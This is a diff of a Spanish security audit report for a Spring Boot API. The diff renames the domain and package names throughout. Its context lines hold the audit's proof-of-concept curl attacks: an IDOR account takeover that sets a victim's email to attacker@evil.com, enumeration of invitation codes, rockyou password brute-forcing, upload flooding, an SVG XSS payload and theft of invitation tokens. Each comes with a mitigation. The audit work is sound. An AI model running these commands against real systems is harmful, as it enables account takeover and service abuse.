@@ -54,7 +54,7 @@ El proyecto tiene una arquitectura RBAC bien pensada en `RbacService` y se aplic
 
 ### S-1 🔴 Crítico — IDOR completo en `UsuarioController`: cualquier autenticado lee/edita/borra/cambia password de cualquier usuario
 **Categoría:** OWASP API1 (BOLA) + API3 (BOPLA) + API5 (BFLA)
-**Ubicación:** `src/main/java/com/compapption/api/controller/UsuarioController.java:34-90` y `service/UsuarioService.java:42-140`
+**Ubicación:** `src/main/java/com/compapptition/api/controller/UsuarioController.java:34-90` y `service/UsuarioService.java:42-140`
 
 **Descripción:**
 `UsuarioController` no tiene **ni un solo `@PreAuthorize`** y los métodos del service solo usan el `id` del path como filtro de búsqueda. Combinado con que cualquier endpoint distinto de `/auth/**` solo requiere `isAuthenticated()` (`SecurityConfig.java:78`), un usuario autenticado básico puede:
@@ -71,23 +71,23 @@ El proyecto tiene una arquitectura RBAC bien pensada en `RbacService` y se aplic
 ```bash
 # Atacante autenticado como usuario "alice" obtiene email de Mario (id=1):
 curl -H "Authorization: Bearer <jwt-de-alice>" \
-     https://api.compapption.com/usuarios/1
+     https://api.compapptition.com/usuarios/1
 # {"id":1,"username":"mario","email":"mario@x.com","nombre":"...","esAdminSistema":true}
 
 # Cambia el email de Mario a uno controlado:
 curl -X PUT -H "Authorization: Bearer <jwt-de-alice>" \
      -H "Content-Type: application/json" \
      -d '{"email":"attacker@evil.com"}' \
-     https://api.compapption.com/usuarios/1
+     https://api.compapptition.com/usuarios/1
 
 # Pide reset password con el nuevo email -> token llega al atacante.
 curl -X POST -H "Content-Type: application/json" \
      -d '{"email":"attacker@evil.com"}' \
-     https://api.compapption.com/auth/recuperar-password
+     https://api.compapptition.com/auth/recuperar-password
 
 # DoS: desactiva la cuenta del admin del sistema:
 curl -X DELETE -H "Authorization: Bearer <jwt-de-alice>" \
-     https://api.compapption.com/usuarios/1
+     https://api.compapptition.com/usuarios/1
 ```
 
 **Impacto:** Confidencialidad (alto), integridad (alto), disponibilidad (alto). **Account takeover** completo de cualquier usuario, incluido el admin del sistema, por cualquier autenticado.
@@ -170,7 +170,7 @@ Con la DB password el atacante se conecta directamente (`mysql -h <DB_HOST_REDAC
 
 **Mitigación:**
 1. **Rotar inmediatamente** la password de la BD MySQL en hosting compartido y el `JWT_SECRET` (regenerar `openssl rand -base64 64`).
-2. **Mover `.env` fuera del repo** (p.ej. `~/.compapption/api.env`) y referenciarlo con `spring.config.import=optional:file:${user.home}/.compapption/api.env[.properties]` o pasar como variables de entorno de OS / contenedor.
+2. **Mover `.env` fuera del repo** (p.ej. `~/.compapptition/api.env`) y referenciarlo con `spring.config.import=optional:file:${user.home}/.compapptition/api.env[.properties]` o pasar como variables de entorno de OS / contenedor.
 3. **Revisar el historial de git** para confirmar que nunca se commiteó:
    ```bash
    git log --all --diff-filter=A -- .env .env.properties application.properties.local
@@ -199,7 +199,7 @@ Además, `UsuarioService.cambiarPassword` **no revoca los refresh tokens existen
 curl -X POST -H "Authorization: Bearer <jwt-atacante>" \
      -H "Content-Type: application/json" \
      -d '{"passwordActual":"<password-victima>","passwordNuevo":"hacked2026"}' \
-     https://api.compapption.com/usuarios/<id-victima>/cambiar-password
+     https://api.compapptition.com/usuarios/<id-victima>/cambiar-password
 # La víctima queda fuera de su cuenta sin saber por qué.
 ```
 
@@ -238,17 +238,17 @@ Implica:
 ```bash
 # Listar equipos públicos (con cualquier JWT válido):
 curl -H "Authorization: Bearer <jwt>" \
-     "https://api.compapption.com/equipos?search=&soloPublicos=true&page=0&size=10"
+     "https://api.compapptition.com/equipos?search=&soloPublicos=true&page=0&size=10"
 
 # Para un equipo cualquiera (id=42), renombrarlo a algo embarazoso:
 curl -X PUT -H "Authorization: Bearer <jwt>" \
      -H "Content-Type: application/json" \
      -d '{"nombre":"DEFACED"}' \
-     https://api.compapption.com/equipos/42
+     https://api.compapptition.com/equipos/42
 
 # O eliminarlo si aún no está inscrito:
 curl -X DELETE -H "Authorization: Bearer <jwt>" \
-     https://api.compapption.com/equipos/42
+     https://api.compapptition.com/equipos/42
 ```
 
 **Impacto:** Integridad (alto), reputación. Trolling masivo de equipos visibles.
@@ -284,13 +284,13 @@ public ResponseEntity<Void> eliminar(...) { ... }
 ```bash
 # Atacante (id=99) se hace manager del equipo 42 en la competición 7:
 curl -X POST -H "Authorization: Bearer <jwt-atacante>" \
-     "https://api.compapption.com/equipos/42/managers?competicionId=7&usuarioId=99"
+     "https://api.compapptition.com/equipos/42/managers?competicionId=7&usuarioId=99"
 
 # A continuación añade un jugador fantasma a placer:
 curl -X POST -H "Authorization: Bearer <jwt-atacante>" \
      -H "Content-Type: application/json" \
      -d '{"nombre":"Hacker","apellidos":"X","fotoUrl":null}' \
-     https://api.compapption.com/equipos/42/jugadores
+     https://api.compapptition.com/equipos/42/jugadores
 ```
 
 **Impacto:** Integridad (alto). Escalada de privilegios horizontal/vertical sobre cualquier equipo del sistema.
@@ -327,7 +327,7 @@ Ejemplos:
 # Enumera todos los equipos privados y captura sus códigos de invitación:
 for id in $(seq 1 1000); do
   curl -s -H "Authorization: Bearer <jwt>" \
-       https://api.compapption.com/equipos/$id/detalle \
+       https://api.compapptition.com/equipos/$id/detalle \
     | jq -r 'select(.publico==false) | "\(.id) \(.nombre) \(.codigoInvitacion)"'
 done
 # Ahora el atacante tiene todos los códigos de los equipos privados del sistema.
@@ -365,7 +365,7 @@ Cualquier autenticado puede consultar la traza de auditoría completa de cualqui
 **Vector de ataque:**
 ```bash
 curl -H "Authorization: Bearer <jwt>" \
-     https://api.compapption.com/logs/entidad/Usuario/1
+     https://api.compapptition.com/logs/entidad/Usuario/1
 # Devuelve histórico de modificaciones de la entidad Usuario id=1 con userId, ip, fecha.
 ```
 
@@ -441,7 +441,7 @@ Y en `JwtAuthenticatorFilter` retirar el bloque "fallback `?token=`".
   - Aumenta el volumen de logs ×10.
   - Si alguna query incluye datos sensibles concatenados (no veo casos, pero es defensa en profundidad), los filtra.
   - Drena rendimiento de I/O.
-- `logging.level.com.compapption.api=DEBUG` y `logging.level.org.springframework.security=DEBUG`: traza interna de seguridad en logs (a veces incluye headers).
+- `logging.level.com.compapptition.api=DEBUG` y `logging.level.org.springframework.security=DEBUG`: traza interna de seguridad en logs (a veces incluye headers).
 
 **Vector de ataque:**
 - Operacional: el día que alguien refactoriza una entidad y reinicia, la BD se queda en estado raro irreversible.
@@ -454,7 +454,7 @@ spring.jpa.hibernate.ddl-auto=validate
 spring.jpa.show-sql=false
 spring.jpa.properties.hibernate.format_sql=false
 logging.level.root=WARN
-logging.level.com.compapption.api=INFO
+logging.level.com.compapptition.api=INFO
 logging.level.org.springframework.security=WARN
 ```
 Para el control de esquema usar **Flyway** o **Liquibase** (migrations versionadas en git).
@@ -517,7 +517,7 @@ for pw in $(cat rockyou.txt); do
   curl -s -o /dev/null -w "%{http_code} $pw\n" \
        -H "Content-Type: application/json" \
        -d "{\"usernameOrEmail\":\"mario\",\"password\":\"$pw\"}" \
-       https://api.compapption.com/auth/login
+       https://api.compapptition.com/auth/login
 done | grep ^200
 ```
 
@@ -629,7 +629,7 @@ for i in $(seq 1 1000); do
   curl -X POST -H "Authorization: Bearer <jwt>" \
        -F "file=@huge.jpg;type=image/jpeg" \
        -F "folder=misc" \
-       https://api.compapption.com/imagenes/upload &
+       https://api.compapptition.com/imagenes/upload &
 done
 ```
 
@@ -638,7 +638,7 @@ done
 curl -X POST -H "Authorization: Bearer <jwt>" \
      -F "file=@xss.svg;type=image/png" \
      -F "folder=escudos" \
-     https://api.compapption.com/imagenes/upload
+     https://api.compapptition.com/imagenes/upload
 # xss.svg contiene <svg onload="alert(document.cookie)">
 ```
 Cloudinary trata el SVG como imagen y devuelve URL `secure_url`. Si la URL termina en `.svg` y se sirve con `Content-Type: image/svg+xml`, abrirla directamente ejecuta JS.
@@ -681,7 +681,7 @@ Ningún `@PreAuthorize` y ninguna validación en `CalendarioService`. Cualquier 
 curl -X POST -H "Authorization: Bearer <jwt>" \
      -H "Content-Type: application/json" \
      -d '{"fechaInicio":"2030-01-01","diasJornada":7}' \
-     https://api.compapption.com/competiciones/42/calendario
+     https://api.compapptition.com/competiciones/42/calendario
 ```
 
 **Impacto:** Integridad (alto). Sabotaje de competiciones de otros admins.
@@ -718,7 +718,7 @@ Múltiples endpoints aceptan `@RequestParam Long usuarioId` y lo pasan al servic
 ```bash
 # Atacante como "alice" lee las invitaciones pendientes de "mario":
 curl -H "Authorization: Bearer <jwt-alice>" \
-     "https://api.compapption.com/invitaciones/pendientes?usuarioId=1"
+     "https://api.compapptition.com/invitaciones/pendientes?usuarioId=1"
 # Devuelve invitaciones de Mario con tokens UUID que el atacante puede aceptar
 ```
 
@@ -728,12 +728,12 @@ curl -H "Authorization: Bearer <jwt-alice>" \
 ```bash
 # 1. Listar invitaciones pendientes ajenas:
 curl -H "Authorization: Bearer <jwt-atacante>" \
-     "https://api.compapption.com/invitaciones/pendientes?usuarioId=<id-victima>" \
+     "https://api.compapptition.com/invitaciones/pendientes?usuarioId=<id-victima>" \
   | jq '.[].token'  # Captura un token "ADMIN_COMPETICION"
 
 # 2. Acepta la invitación pero asociándola a SU PROPIO usuarioId:
 curl -X PUT -H "Authorization: Bearer <jwt-atacante>" \
-     "https://api.compapption.com/invitaciones/<token-robado>/aceptar?usuarioId=<id-atacante>"
+     "https://api.compapptition.com/invitaciones/<token-robado>/aceptar?usuarioId=<id-atacante>"
 
 # 3. Ahora el atacante es ADMIN_COMPETICION de una competición ajena.
 ```
@@ -854,7 +854,7 @@ Permite a un atacante enumerar emails y usernames registrados. Es el **mismo pro
 ```bash
 # ¿Está mario@gmail.com registrado?
 curl -X POST -d '{"username":"x_random","email":"mario@gmail.com","password":"abcdef"}' \
-     https://api.compapption.com/auth/registro
+     https://api.compapptition.com/auth/registro
 # Si responde "El email ya está registrado" -> sí.
 ```
 
@@ -929,12 +929,12 @@ Permite cualquier origen `http://localhost:*` con credenciales. En producción e
 - Una herramienta local maliciosa (extensión de Chrome, dev tool de otra app que escuche en localhost) podría hacer requests con credenciales.
 - Combinado con S-1 IDOR, un usuario que abra accidentalmente otra app local mientras tiene la sesión abierta filtraría la cookie.
 
-`frontendUrl` se inyecta desde `app.frontend-url=${FRONTEND_URL}` (`http://localhost:4200` en dev, `https://api.compapption.com` en prod-config — pero la URL de **frontend** prod no aparece en `.env`, solo `http://localhost:4200`). Validar que en producción esté el dominio correcto.
+`frontendUrl` se inyecta desde `app.frontend-url=${FRONTEND_URL}` (`http://localhost:4200` en dev, `https://api.compapptition.com` en prod-config — pero la URL de **frontend** prod no aparece en `.env`, solo `http://localhost:4200`). Validar que en producción esté el dominio correcto.
 
 **Mitigación:**
 ```java
 // SecurityConfig.java - en perfil prod:
-configuration.setAllowedOrigins(List.of("https://www.compapption.com")); // exacto, sin patterns
+configuration.setAllowedOrigins(List.of("https://www.compapptition.com")); // exacto, sin patterns
 configuration.setAllowedOriginPatterns(List.of()); // vacío
 
 // CorsConfig.java - retirar la regla "startsWith http://localhost" en prod o eliminar el filtro
@@ -1063,7 +1063,7 @@ El frontend no parece usar `[innerHTML]` ni `bypassSecurityTrust*` (he validado 
 Content-Security-Policy:
   default-src 'self';
   img-src 'self' https://res.cloudinary.com data:;
-  connect-src 'self' https://api.compapption.com;
+  connect-src 'self' https://api.compapptition.com;
   script-src 'self';
   style-src 'self' 'unsafe-inline';
   frame-ancestors 'none';
@@ -1096,7 +1096,7 @@ Content-Security-Policy:
 
 **Descripción:**
 ```
-logging.level.com.compapption.api=DEBUG
+logging.level.com.compapptition.api=DEBUG
 logging.level.org.springframework.security=DEBUG
 ```
 DEBUG puede filtrar headers (Authorization parcial), parámetros de requests, datos de seguridad. En producción debería ser `INFO` o `WARN`.
